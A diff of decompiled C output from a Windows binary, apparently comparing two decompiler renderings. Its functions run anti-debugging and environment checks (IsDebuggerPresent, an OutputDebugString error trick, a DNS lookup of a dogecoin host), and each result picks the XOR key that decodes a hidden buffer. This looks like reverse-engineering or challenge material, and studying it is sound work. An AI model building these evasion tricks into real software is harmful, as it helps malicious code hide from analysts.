-  101, 110, 116, 0, 0, 197, 1, 71, 101, 116, 67, 117, 114, 114, 101, 110, 116, 84, 104, 114, 101, 97, 100, 73, 100, 0, 0, 235, 2, 73, 110, 116, 
-  101, 114, 108, 111, 99, 107, 101, 100, 68, 101, 99, 114, 101, 109, 101, 110, 116, 0, 0, 167, 3, 81, 117, 101, 114, 121, 80, 101, 114, 102, 
-  111, 114, 109, 97, 110, 99, 101, 67, 111, 117, 110, 116, 101, 114, 0, 147, 2, 71, 101, 116, 84, 105, 99, 107, 67, 111, 117, 110, 116, 0, 0, 
-  193, 1, 71, 101, 116, 67, 117, 114, 114, 101, 110, 116, 80, 114, 111, 99, 101, 115, 115, 73, 100, 0, 63, 3, 76, 111, 97, 100, 76, 105, 98, 
-  114, 97, 114, 121, 87, 0, 0, 178, 4, 83, 108, 101, 101, 112, 0, 223, 1, 71, 101, 116, 69, 120, 105, 116, 67, 111, 100, 101, 80, 114, 111, 99, 
-  101, 115, 115, 0, 0, 249, 4, 87, 97, 105, 116, 70, 111, 114, 83, 105, 110, 103, 108, 101, 79, 98, 106, 101, 99, 116, 0, 164, 0, 67, 114, 101, 
-  97, 116, 101, 80, 114, 111, 99, 101, 115, 115, 65, 0, 0, 114, 1, 71, 101, 116, 67, 80, 73, 110, 102, 111, 0, 104, 1, 71, 101, 116, 65, 67, 
-  80, 0, 0, 55, 2, 71, 101, 116, 79, 69, 77, 67, 80, 0, 0, 10, 3, 73, 115, 86, 97, 108, 105, 100, 67, 111, 100, 101, 80, 97, 103, 101, 0, 136, 
-  0, 67, 114, 101, 97, 116, 101, 70, 105, 108, 101, 65, 0, 102, 4, 83, 101, 116, 70, 105, 108, 101, 80, 111, 105, 110, 116, 101, 114, 0, 0, 36, 
-  5, 87, 114, 105, 116, 101, 67, 111, 110, 115, 111, 108, 101, 87, 0, 103, 3, 77, 117, 108, 116, 105, 66, 121, 116, 101, 84, 111, 87, 105, 100, 
-  101, 67, 104, 97, 114, 0, 135, 4, 83, 101, 116, 83, 116, 100, 72, 97, 110, 100, 108, 101, 0, 0, 87, 1, 70, 108, 117, 115, 104, 70, 105, 108, 
-  101, 66, 117, 102, 102, 101, 114, 115, 0, 0, 4, 3, 73, 115, 80, 114, 111, 99, 101, 115, 115, 111, 114, 70, 101, 97, 116, 117, 114, 101, 80, 
-  114, 101, 115, 101, 110, 116, 0, 212, 2, 72, 101, 97, 112, 83, 105, 122, 101, 0, 0, 210, 2, 72, 101, 97, 112, 82, 101, 65, 108, 108, 111, 99, 
-  0, 100, 0, 67, 111, 109, 112, 97, 114, 101, 83, 116, 114, 105, 110, 103, 87, 0, 0, 86, 4, 83, 101, 116, 69, 110, 118, 105, 114, 111, 110, 
-  109, 101, 110, 116, 86, 97, 114, 105, 97, 98, 108, 101, 65, 0, 45, 3, 76, 67, 77, 97, 112, 83, 116, 114, 105, 110, 103, 87, 0, 0, 105, 2, 71, 
-  101, 116, 83, 116, 114, 105, 110, 103, 84, 121, 112, 101, 87, 0, 0, 83, 4, 83, 101, 116, 69, 110, 100, 79, 102, 70, 105, 108, 101, 0, 0, 74, 
-  2, 71, 101, 116, 80, 114, 111, 99, 101, 115, 115, 72, 101, 97, 112, 0, 0, 192, 3, 82, 101, 97, 100, 70, 105, 108, 101, 0, 0, 143, 0, 67, 114, 
-  101, 97, 116, 101, 70, 105, 108, 101, 87},
+  {(void *)sub_4026a1, 0, (char *)&byte_4104ac + 16, (void *)0x2ULL, (char *)&byte_4104ac + 28, (char *)&byte_4104ac + 56, 0, (void *)&off_412000, 
+  0, (void *)0xffffffffULL, 0, (void *)0xcULL, (void *)sub_4026d3, 0, (void *)&off_41201c, 0, (void *)0xffffffffULL, 0, (void *)0xcULL, 
+  (void *)sub_406d57, (void *)0xfffffffeULL, 0, (void *)0xffffffccULL, 0, (void *)0xfffffffeULL, (void *)sub_4028bc, (void *)sub_4028d0, 0, 
+  (void *)0xfffffffeULL, 0, (void *)0xffffffc0ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_402c78, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40392d, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd0ULL, 0, 
+  (void *)0xfffffffeULL, 0, (void *)sub_404e4d, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd0ULL, 0, (void *)0xfffffffeULL, 0, 
+  (void *)sub_4058dc, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffccULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_405a8e, 0, 0, 
+  (void *)sub_405a5a, (void *)0xfffffffeULL, 0, (void *)0xffffffb4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40607f, 0, 
+  (void *)0xfffffffeULL, 0, (void *)0xffffffd8ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_406528, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_406569, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd0ULL, 0, 
+  (void *)0xfffffffeULL, 0, (void *)sub_406bbe, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, 
+  (void *)sub_406eca, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd8ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_407845, 
+  (void *)0xfffffffeULL, 0, (void *)sub_407854, (void *)0xfffffffeULL, 0, (void *)0xffffffd8ULL, 0, (void *)0xfffffffeULL, 0, 
+  (void *)sub_407a07, (void *)0xfffffffeULL, 0, (void *)sub_407a13, (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 
+  0, (void *)sub_407dae, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd8ULL, 0, (void *)0xfffffffeULL, (void *)sub_407e0a, (void *)sub_407e0e, 
+  0, (void *)0xfffffffeULL, 0, (void *)0xffffffc0ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_407ff7, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffd8ULL, 0, (void *)0xfffffffeULL, (void *)sub_40819b, (void *)sub_4081ae, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd0ULL, 
+  0, (void *)0xfffffffeULL, 0, (void *)sub_4091e2, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, 
+  (void *)sub_4094fc, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffccULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_4098ce, 0, 
+  (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_409c52, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffccULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40a67a, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffccULL, 0, 
+  (void *)0xfffffffeULL, 0, (void *)sub_40acfc, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, 
+  (void *)sub_40b0fc, 0, (void *)0xfffffffeULL, 0, (void *)0xffffffc8ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40b2c1, 0, 0, 
+  (void *)sub_40b1fd, (void *)0xfffffffeULL, 0, (void *)0xffffffd0ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40b398, 0, 
+  (void *)0xfffffffeULL, 0, (void *)0xffffffd4ULL, 0, (void *)0xfffffffeULL, 0, (void *)sub_40b795, 0, (void *)0xfffffffeULL, 0, 
+  (void *)0xffffffd0ULL, 0, (void *)0xfffffffeULL, (void *)sub_401229, (void *)sub_40122f, (void *)0x10a34ULL, 0, 0, (void *)0x10a44ULL, 
+  (void *)0xe148ULL, (void *)0x10a20ULL, 0, 0, (void *)0x10a9eULL, (void *)0xe134ULL, (void *)0x108ecULL, 0, 0, (void *)0x10b02ULL, 
+  (void *)0xe000ULL, 0, 0, 0, 0, 0, (void *)0x10d9aULL, (void *)0x11030ULL, (void *)0x11024ULL, (void *)0x11012ULL, (void *)0x11002ULL, 
+  (void *)0x10ff0ULL, (void *)0x10aaaULL, (void *)0x10ab8ULL, (void *)0x10aceULL, (void *)0x10adeULL, (void *)0x10aeeULL, (void *)0x10b10ULL, 
+  (void *)0x10b1cULL, (void *)0x10b36ULL, (void *)0x10b48ULL, (void *)0x10b5eULL, (void *)0x10b72ULL, (void *)0x10b86ULL, (void *)0x10ba2ULL, 
+  (void *)0x10bc0ULL, (void *)0x10bd2ULL, (void *)0x10be6ULL, (void *)0x10bf6ULL, (void *)0x10c02ULL, (void *)0x10c12ULL, (void *)0x10c28ULL, 
+  (void *)0x10c36ULL, (void *)0x10c46ULL, (void *)0x10c52ULL, (void *)0x10c68ULL, (void *)0x10c80ULL, (void *)0x10c98ULL, (void *)0x10cc0ULL, 
+  (void *)0x10cccULL, (void *)0x10ce2ULL, (void *)0x10cf2ULL, (void *)0x10d04ULL, (void *)0x10d1eULL, (void *)0x10d2cULL, (void *)0x10d3eULL, 
+  (void *)0x10d54ULL, (void *)0x10d6eULL, (void *)0x10d88ULL, (void *)0x10da8ULL, (void *)0x10dbaULL, (void *)0x10dd2ULL, (void *)0x10ddeULL, 
+  (void *)0x10decULL, (void *)0x10dfaULL, (void *)0x10e04ULL, (void *)0x10e1cULL, (void *)0x10e32ULL, (void *)0x10e4aULL, (void *)0x10e64ULL, 
+  (void *)0x10e74ULL, (void *)0x10e8aULL, (void *)0x10e9aULL, (void *)0x10ea2ULL, (void *)0x10eb8ULL, (void *)0x10eceULL, (void *)0x10ee0ULL, 
+  (void *)0x10eecULL, (void *)0x10ef6ULL, (void *)0x10f02ULL, (void *)0x10f14ULL, (void *)0x10f22ULL, (void *)0x10f34ULL, (void *)0x10f44ULL, 
+  (void *)0x10f5aULL, (void *)0x10f6aULL, (void *)0x10f7eULL, (void *)0x10f9aULL, (void *)0x10fa6ULL, (void *)0x10fb4ULL, (void *)0x10fc6ULL, 
+  (void *)0x10fe0ULL, 0, (void *)0x10a88ULL, (void *)0x10a74ULL, (void *)0x10a60ULL, (void *)0x10a50ULL, 0, (void *)0x8000000cULL, 
+  (void *)0x80000073ULL, (void *)0x80000034ULL, 0, (void *)0x5f325357ULL, (void *)0x642e3233ULL, (void *)0x6c6cULL, (void *)0x6e49009aULL, 
+  (void *)0x6e726574ULL, (void *)0x704f7465ULL, (void *)0x576e65ULL, (void *)0x6e490099ULL, (void *)0x6e726574ULL, (void *)0x704f7465ULL, 
+  (void *)0x72556e65ULL, (void *)0x576cULL, (void *)0x6e49009fULL, (void *)0x6e726574ULL, (void *)0x65527465ULL, (void *)0x69466461ULL, 
+  (void *)0x656cULL, (void *)0x6e49006bULL, (void *)0x6e726574ULL, (void *)0x6c437465ULL, (void *)0x4865736fULL, (void *)0x6c646e61ULL, 
+  (void *)0x49570065ULL, (void *)0x454e494eULL, (void *)0x6c642e54ULL, (void *)0x119006cULL, (void *)0x74697845ULL, (void *)0x636f7250ULL, 
+  (void *)0x737365ULL, (void *)0x754f038aULL, (void *)0x74757074ULL, (void *)0x75626544ULL, (void *)0x72745367ULL, (void *)0x57676e69ULL, 
+  (void *)0x2020000ULL, (void *)0x4c746547ULL, (void *)0x45747361ULL, (void *)0x726f7272ULL, (void *)0x4730000ULL, (void *)0x4c746553ULL, 
+  (void *)0x45747361ULL, (void *)0x726f7272ULL, (void *)0x3000000ULL, (void *)0x65447349ULL, (void *)0x67677562ULL, (void *)0x72507265ULL, 
+  (void *)0x6e657365ULL, (void *)0x454b0074ULL, (void *)0x4c454e52ULL, (void *)0x642e3233ULL, (void *)0x6c6cULL, (void *)0x654802cbULL, 
+  (void *)0x6c417061ULL, (void *)0x636f6cULL, (void *)0x65470279ULL, (void *)0x73795374ULL, (void *)0x546d6574ULL, (void *)0x41656d69ULL, 
+  (void *)0x6c694673ULL, (void *)0x6d695465ULL, (void *)0x1860065ULL, (void *)0x43746547ULL, (void *)0x616d6d6fULL, (void *)0x694c646eULL, 
+  (void *)0x41656eULL, (void *)0x654802d3ULL, (void *)0x65537061ULL, (void *)0x666e4974ULL, (void *)0x616d726fULL, (void *)0x6e6f6974ULL, 
+  (void *)0x4c00000ULL, (void *)0x6d726554ULL, (void *)0x74616e69ULL, (void *)0x6f725065ULL, (void *)0x73736563ULL, (void *)0x1c00000ULL, 
+  (void *)0x43746547ULL, (void *)0x65727275ULL, (void *)0x7250746eULL, (void *)0x7365636fULL, (void *)0x4d30073ULL, (void *)0x61686e55ULL, 
+  (void *)0x656c646eULL, (void *)0x63784564ULL, (void *)0x69747065ULL, (void *)0x69466e6fULL, (void *)0x7265746cULL, (void *)0x4a50000ULL, 
+  (void *)0x55746553ULL, (void *)0x6e61686eULL, (void *)0x64656c64ULL, (void *)0x65637845ULL, (void *)0x6f697470ULL, (void *)0x6c69466eULL, 
+  (void *)0x726574ULL, (void *)0x65470245ULL, (void *)0x6f725074ULL, (void *)0x64644163ULL, (void *)0x73736572ULL, (void *)0x2180000ULL, 
+  (void *)0x4d746547ULL, (void *)0x6c75646fULL, (void *)0x6e614865ULL, (void *)0x57656c64ULL, (void *)0xca0000ULL, (void *)0x6f636544ULL, 
+  (void *)0x6f506564ULL, (void *)0x65746e69ULL, (void *)0x5250072ULL, (void *)0x74697257ULL, (void *)0x6c694665ULL, (void *)0x2640065ULL, 
+  (void *)0x53746547ULL, (void *)0x61486474ULL, (void *)0x656c646eULL, (void *)0x2140000ULL, (void *)0x4d746547ULL, (void *)0x6c75646fULL, 
+  (void *)0x6c694665ULL, (void *)0x6d614e65ULL, (void *)0x5765ULL, (void *)0x654802cdULL, (void *)0x72437061ULL, (void *)0x65746165ULL, 
+  (void *)0xea0000ULL, (void *)0x6f636e45ULL, (void *)0x6f506564ULL, (void *)0x65746e69ULL, (void *)0x2cf0072ULL, (void *)0x70616548ULL, 
+  (void *)0x65657246ULL, (void *)0x1e50000ULL, (void *)0x46746547ULL, (void *)0x41656c69ULL, (void *)0x69727474ULL, (void *)0x65747562ULL, 
+  (void *)0x4173ULL, (void *)0x6e4500eeULL, (void *)0x43726574ULL, (void *)0x69746972ULL, (void *)0x536c6163ULL, (void *)0x69746365ULL, 
+  (void *)0x6e6fULL, (void *)0x654c0339ULL, (void *)0x43657661ULL, (void *)0x69746972ULL, (void *)0x536c6163ULL, (void *)0x69746365ULL, 
+  (void *)0x6e6fULL, (void *)0x6e4902e3ULL, (void *)0x61697469ULL, (void *)0x657a696cULL, (void *)0x74697243ULL, (void *)0x6c616369ULL, 
+  (void *)0x74636553ULL, (void *)0x416e6f69ULL, (void *)0x7053646eULL, (void *)0x6f436e69ULL, (void *)0x746e75ULL, (void *)0x74520418ULL, 
+  (void *)0x776e556cULL, (void *)0x646e69ULL, (void *)0x69570511ULL, (void *)0x68436564ULL, (void *)0x6f547261ULL, (void *)0x746c754dULL, 
+  (void *)0x74794269ULL, (void *)0x19a0065ULL, (void *)0x43746547ULL, (void *)0x6f736e6fULL, (void *)0x5043656cULL, (void *)0x1ac0000ULL, 
+  (void *)0x43746547ULL, (void *)0x6f736e6fULL, (void *)0x6f4d656cULL, (void *)0x6564ULL, (void *)0x65470298ULL, (void *)0x6d695474ULL, 
+  (void *)0x6e6f5a65ULL, (void *)0x666e4965ULL, (void *)0x616d726fULL, (void *)0x6e6f6974ULL, (void *)0x520000ULL, (void *)0x736f6c43ULL, 
+  (void *)0x6e614865ULL, (void *)0x656c64ULL, (void *)0x615203b1ULL, (void *)0x45657369ULL, (void *)0x70656378ULL, (void *)0x6e6f6974ULL, 
+  (void *)0x2130000ULL, (void *)0x4d746547ULL, (void *)0x6c75646fULL, (void *)0x6c694665ULL, (void *)0x6d614e65ULL, (void *)0x4165ULL, 
+  (void *)0x72460161ULL, (void *)0x6e456565ULL, (void *)0x6f726976ULL, (void *)0x6e656d6eULL, (void *)0x72745374ULL, (void *)0x73676e69ULL, 
+  (void *)0x1da0057ULL, (void *)0x45746547ULL, (void *)0x7269766eULL, (void *)0x656d6e6fULL, (void *)0x7453746eULL, (void *)0x676e6972ULL, 
+  (void *)0x5773ULL, (void *)0x6553046fULL, (void *)0x6e614874ULL, (void *)0x43656c64ULL, (void *)0x746e756fULL, (void *)0x1f30000ULL, 
+  (void *)0x46746547ULL, (void *)0x54656c69ULL, (void *)0x657079ULL, (void *)0x65470263ULL, (void *)0x61745374ULL, (void *)0x70757472ULL, 
+  (void *)0x6f666e49ULL, (void *)0xd10057ULL, (void *)0x656c6544ULL, (void *)0x72436574ULL, (void *)0x63697469ULL, (void *)0x65536c61ULL, 
+  (void *)0x6f697463ULL, (void *)0x4c5006eULL, (void *)0x41736c54ULL, (void *)0x636f6c6cULL, (void *)0x4c70000ULL, (void *)0x47736c54ULL, 
+  (void *)0x61567465ULL, (void *)0x65756cULL, (void *)0x6c5404c8ULL, (void *)0x74655373ULL, (void *)0x756c6156ULL, (void *)0x4c60065ULL, 
+  (void *)0x46736c54ULL, (void *)0x656572ULL, (void *)0x6e4902efULL, (void *)0x6c726574ULL, (void *)0x656b636fULL, (void *)0x636e4964ULL, 
+  (void *)0x656d6572ULL, (void *)0x746eULL, (void *)0x654701c5ULL, (void *)0x72754374ULL, (void *)0x746e6572ULL, (void *)0x65726854ULL, 
+  (void *)0x64496461ULL, (void *)0x2eb0000ULL, (void *)0x65746e49ULL, (void *)0x636f6c72ULL, (void *)0x4464656bULL, (void *)0x65726365ULL, 
+  (void *)0x746e656dULL, (void *)0x3a70000ULL, (void *)0x72657551ULL, (void *)0x72655079ULL, (void *)0x6d726f66ULL, (void *)0x65636e61ULL, 
+  (void *)0x6e756f43ULL, (void *)0x726574ULL, (void *)0x65470293ULL, (void *)0x63695474ULL, (void *)0x756f436bULL, (void *)0x746eULL, 
+  (void *)0x654701c1ULL, (void *)0x72754374ULL, (void *)0x746e6572ULL, (void *)0x636f7250ULL, (void *)0x49737365ULL, (void *)0x33f0064ULL, 
+  (void *)0x64616f4cULL, (void *)0x7262694cULL, (void *)0x57797261ULL, (void *)0x4b20000ULL, (void *)0x65656c53ULL, (void *)0x1df0070ULL, 
+  (void *)0x45746547ULL, (void *)0x43746978ULL, (void *)0x5065646fULL, (void *)0x65636f72ULL, (void *)0x7373ULL, (void *)0x615704f9ULL, 
+  (void *)0x6f467469ULL, (void *)0x6e695372ULL, (void *)0x4f656c67ULL, (void *)0x63656a62ULL, (void *)0xa40074ULL, (void *)0x61657243ULL, 
+  (void *)0x72506574ULL, (void *)0x7365636fULL, (void *)0x4173ULL, (void *)0x65470172ULL, (void *)0x49504374ULL, (void *)0x6f666eULL, 
+  (void *)0x65470168ULL, (void *)0x50434174ULL, (void *)0x2370000ULL, (void *)0x4f746547ULL, (void *)0x50434d45ULL, (void *)0x30a0000ULL, 
+  (void *)0x61567349ULL, (void *)0x4364696cULL, (void *)0x5065646fULL, (void *)0x656761ULL, (void *)0x72430088ULL, (void *)0x65746165ULL, 
+  (void *)0x656c6946ULL, (void *)0x4660041ULL, (void *)0x46746553ULL, (void *)0x50656c69ULL, (void *)0x746e696fULL, (void *)0x7265ULL, 
+  (void *)0x72570524ULL, (void *)0x43657469ULL, (void *)0x6f736e6fULL, (void *)0x57656cULL, (void *)0x754d0367ULL, (void *)0x4269746cULL, 
+  (void *)0x54657479ULL, (void *)0x6469576fULL, (void *)0x61684365ULL, (void *)0x4870072ULL, (void *)0x53746553ULL, (void *)0x61486474ULL, 
+  (void *)0x656c646eULL, (void *)0x1570000ULL, (void *)0x73756c46ULL, (void *)0x6c694668ULL, (void *)0x66754265ULL, (void *)0x73726566ULL, 
+  (void *)0x3040000ULL, (void *)0x72507349ULL, (void *)0x7365636fULL, (void *)0x46726f73ULL, (void *)0x75746165ULL, (void *)0x72506572ULL, 
+  (void *)0x6e657365ULL, (void *)0x2d40074ULL, (void *)0x70616548ULL, (void *)0x657a6953ULL, (void *)0x2d20000ULL, (void *)0x70616548ULL, 
+  (void *)0x6c416552ULL, (void *)0x636f6cULL, (void *)0x6f430064ULL, (void *)0x7261706dULL, (void *)0x72745365ULL, (void *)0x57676e69ULL, 
+  (void *)0x4560000ULL, (void *)0x45746553ULL, (void *)0x7269766eULL, (void *)0x656d6e6fULL, (void *)0x6156746eULL, (void *)0x62616972ULL, 
+  (void *)0x41656cULL, (void *)0x434c032dULL, (void *)0x5370614dULL, (void *)0x6e697274ULL, (void *)0x5767ULL, (void *)0x65470269ULL, 
+  (void *)0x72745374ULL, (void *)0x54676e69ULL, (void *)0x57657079ULL, (void *)0x4530000ULL, (void *)0x45746553ULL, (void *)0x664f646eULL, 
+  (void *)0x656c6946ULL, (void *)0x24a0000ULL, (void *)0x50746547ULL, (void *)0x65636f72ULL, (void *)0x65487373ULL, (void *)0x7061ULL, 
+  (void *)0x655203c0ULL, (void *)0x69466461ULL, (void *)0x656cULL, (void *)0x7243008fULL, (void *)0x65746165ULL, (void *)0x656c6946ULL, 
+  (void *)0x57ULL},
 };
 __declspec(align(16)) struct data_412000 data_412000 = {
   {(void *)&off_40ed3c},
-  {0, 0, 0, 0, 46, 63, 65, 86, 98, 97, 100, 95, 97, 108, 108, 111, 99, 64, 115, 116, 100, 64, 64},
+  "\000"
+  "\000"
+  "\000"
+  "\000"
+  ".?AVbad_alloc@std@@",
   {(void *)&off_40ed3c},
-  {0, 0, 0, 0, 46, 63, 65, 86, 101, 120, 99, 101, 112, 116, 105, 111, 110, 64, 115, 116, 100, 64, 64},
+  "\000"
+  "\000"
+  "\000"
+  "\000"
+  ".?AVexception@std@@",
   1,
   -1153374642,
   0x44bf19b1,
@@ -1593,7 +1352,11 @@ struct data_412478 data_412478 = {
   "PDT",
   {(void *)&byte_412488, (void *)&byte_4124c8},
   {(void *)&off_40ed3c},
-  {0, 0, 0, 0, 46, 63, 65, 86, 116, 121, 112, 101, 95, 105, 110, 102, 111, 64, 64},
+  "\000"
+  "\000"
+  "\000"
+  "\000"
+  ".?AVtype_info@@",
   {255, 255, 255, 255, 128, 10},
   -1,
   -1,
@@ -1649,19 +1412,9 @@ struct data_412478 data_412478 = {
   (void *)&byte_40eed4},
   {0},
   {1},
-  {(void *)&byte_412bec},
-  {0},
-  {(void *)&byte_412bec},
-  {0},
-  {(void *)&byte_412bec},
-  {0},
-  {(void *)&byte_412bec},
-  {0},
-  {(void *)&byte_412bec},
-  {0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 1, 0, 0, 0, 1},
-  {(void *)&dword_412ed8},
-  {0},
-  {(void *)&byte_40f388, (void *)&byte_40f810, (void *)&byte_40f990, (void *)&off_412bf0},
+  {(void *)&byte_412bec, 0, 0, 0, (void *)&byte_412bec, 0, 0, 0, (void *)&byte_412bec, 0, 0, 0, (void *)&byte_412bec, 0, 0, 0, (void *)&byte_412bec, 
+  0, 0, 0, (void *)0x1ULL, (void *)0x1ULL, 0, 0, 0, (void *)&dword_412ed8, 0, 0, (void *)&byte_40f388, (void *)&byte_40f810, (void *)&byte_40f990, 
+  (void *)&off_412bf0},
   (int)(void *)&byte_412d58,
   {(void *)&byte_412d58, (void *)&byte_4126c8},
   {0, 0, 0, 0, 32, 5, 147, 25},
@@ -3921,11 +3674,11 @@ __declspec(allocate(".CRT$XCU")) void (__cdecl *const startup_4)(void) = (void (
 
 void __cdecl sub_401000(int a1, int a2, unsigned int a3)
 {
-  unsigned int count;
+  unsigned int v1;
   unsigned int v2;
 
-  count = dword_519438;
-  for (v2 = 0; v2 < count; v2++) {
+  v1 = dword_519438;
+  for (v2 = 0; v2 < v1; v2++) {
     *(_BYTE *)(v2 + a2) ^= *(_BYTE *)(v2 % a3 + a1);
   }
   return;
@@ -3935,19 +3688,19 @@ void __cdecl sub_401000(int a1, int a2, unsigned int a3)
 int __cdecl sub_401030(void)
 {
   int v1;
-  unsigned int count;
+  unsigned int v2;
   unsigned int v3;
   unsigned int v4;
 
   v1 = IsDebuggerPresent();
-  count = dword_519438;
+  v2 = dword_519438;
   if (v1 == 0) {
-    for (v3 = 0; v3 < count; v3++) {
+    for (v3 = 0; v3 < v2; v3++) {
       *(_BYTE *)(v3 + (int)&byte_4131f8) ^= *(_BYTE *)(v3 % 19 + (int)&byte_413060);
     }
     return 1;
   }
-  for (v4 = 0; v4 < count; v4++) {
+  for (v4 = 0; v4 < v2; v4++) {
     // never ran
     *(_BYTE *)(v4 + (int)&byte_4131f8) ^= *(_BYTE *)(v4 % 13 + (int)&byte_413074);
   }
@@ -3989,25 +3742,25 @@ void __cdecl sub_4011d0(void)
 
 int __cdecl sub_4012a0(void)
 {
-  int error_code;
-  unsigned int count;
+  int v1;
+  unsigned int v2;
   unsigned int v3;
   unsigned int v4;
 
   SetLastError(4660);
   OutputDebugStringW("bah!");
-  error_code = GetLastError();
-  count = dword_519438;
-  if (error_code != 4660) {
+  v1 = GetLastError();
+  v2 = dword_519438;
+  if (v1 != 4660) {
     // never ran
     v3 = 0;
-    while (v3 < count) {
+    while (v3 < v2) {
       *(_BYTE *)(v3 + (int)&byte_4131f8) ^= *(_BYTE *)(v3 % 27 + (int)&byte_4130dc);
       v3++;
     }
     return 1;
   }
-  for (v4 = 0; v4 < count; v4++) {
+  for (v4 = 0; v4 < v2; v4++) {
     *(_BYTE *)(v4 + (int)&byte_4131f8) ^= *(_BYTE *)(v4 % 28 + (int)&byte_4130f8);
   }
   return 1;
@@ -4018,9 +3771,9 @@ int __cdecl sub_401350(void)
 {
   int v1;
   unsigned int v2;
-  unsigned int count;
+  unsigned int v3;
   unsigned int v4;
-  unsigned int count2;
+  unsigned int v5;
   unsigned int v6;
 
   v1 = 0;
@@ -4031,14 +3784,14 @@ int __cdecl sub_401350(void)
   }
   if (v1 == 85) {
     // never ran
-    count = dword_519438;
-    for (v4 = 0; v4 < count; v4++) {
+    v3 = dword_519438;
+    for (v4 = 0; v4 < v3; v4++) {
       *(_BYTE *)(v4 + (int)&byte_4131f8) ^= *(_BYTE *)(v4 % 26 + (int)&byte_41311c);
     }
     return 0;
   }
-  count2 = dword_519438;
-  for (v6 = 0; v6 < count2; v6++) {
+  v5 = dword_519438;
+  for (v6 = 0; v6 < v5; v6++) {
     *(_BYTE *)(v6 + (int)&byte_4131f8) ^= *(_BYTE *)(v6 % 17 + (int)&byte_413138);
   }
   return 0;
@@ -4067,23 +3820,23 @@ int __cdecl sub_4013f0(void)
 int __fastcall sub_401460(int a1)
 {
   int v1;
-  unsigned int count;
+  unsigned int v2;
   unsigned int v3;
-  unsigned int count2;
+  unsigned int v4;
   unsigned int v5;
   _BYTE var_C [8];
 
   sub_402650(a1, var_C);
   v1 = sub_402548(var_C);
   if (*(int *)(v1 + 24) != 5) {
-    count = dword_519438;
-    for (v3 = 0; v3 < count; v3++) {
+    v2 = dword_519438;
+    for (v3 = 0; v3 < v2; v3++) {
       *(_BYTE *)(v3 + (int)&byte_4131f8) ^= *(_BYTE *)((v3 & 3) + (int)&byte_41318c);
     }
     return 1;
   }
-  count2 = dword_519438;
-  for (v5 = 0; v5 < count2; v5++) {
+  v4 = dword_519438;
+  for (v5 = 0; v5 < v4; v5++) {
     // never ran
     *(_BYTE *)(v5 + (int)&byte_4131f8) ^= *(_BYTE *)(v5 % 9 + (int)&byte_413180);
   }
@@ -4096,14 +3849,14 @@ int __fastcall sub_401460(int a1)
 int __cdecl sub_401590(void)
 {
   int v1;
-  unsigned int count;
+  unsigned int v2;
   unsigned int v3;
   int v4;
   int v5;
   unsigned __int8 v6;
-  unsigned int count2;
+  unsigned int v7;
   unsigned int v8;
-  unsigned int count3;
+  unsigned int v9;
   unsigned int v10;
   _BYTE var_19C [404];
 
@@ -4111,8 +3864,8 @@ int __cdecl sub_401590(void)
   v1 = WS2_32_52("www.dogecoin.com");
   if (*(_WORD *)(v1 + 8) != 2) {
     // never ran
-    count = dword_519438;
-    for (v3 = 0; v3 < count; v3++) {
+    v2 = dword_519438;
+    for (v3 = 0; v3 < v2; v3++) {
       *(_BYTE *)(v3 + (int)&byte_4131f8) ^= *(_BYTE *)(v3 % 12 + (int)&byte_4131cc);
     }
     return 1;
@@ -4132,14 +3885,14 @@ int __cdecl sub_401590(void)
         continue;
       }
     }
-    count2 = dword_519438;
-    for (v8 = 0; v8 < count2; v8++) {
+    v7 = dword_519438;
+    for (v8 = 0; v8 < v7; v8++) {
       *(_BYTE *)(v8 + (int)&byte_4131f8) ^= *(_BYTE *)(v8 % 12 + (int)&byte_4131cc);
     }
     return 1;
   }
-  count3 = dword_519438;
-  for (v10 = 0; v10 < count3; v10++) {
+  v9 = dword_519438;
+  for (v10 = 0; v10 < v9; v10++) {
     // never ran
     *(_BYTE *)(v10 + (int)&byte_4131f8) ^= *(_BYTE *)((v10 & 0xf) + (int)&byte_4131bc);
   }
@@ -4161,7 +3914,7 @@ void __cdecl sub_401c1c(void)
   int unaff_RBP;
   int in_stack_0;
   int v1;
-  int process;
+  int v2;
 
   if (in_RCX == dword_41203c) {
     return;
@@ -4203,8 +3956,8 @@ void __cdecl sub_401c1c(void)
     // never ran
     sub_407c35();
   }
-  process = GetCurrentProcess();
-  TerminateProcess(process,-0x3ffffbf7);
+  v2 = GetCurrentProcess();
+  TerminateProcess(v2,-0x3ffffbf7);
   return;
 }
 
@@ -4538,11 +4291,11 @@ int __cdecl sub_402a92(unsigned int a1, unsigned int a2)
 
 int __cdecl sub_402f03(void)
 {
-  int heap;
+  int v1;
 
-  heap = HeapCreate(0, 4096, 0);
-  dword_519e00 = heap;
-  return heap != 0;
+  v1 = HeapCreate(0, 4096, 0);
+  dword_519e00 = v1;
+  return v1 != 0;
 }
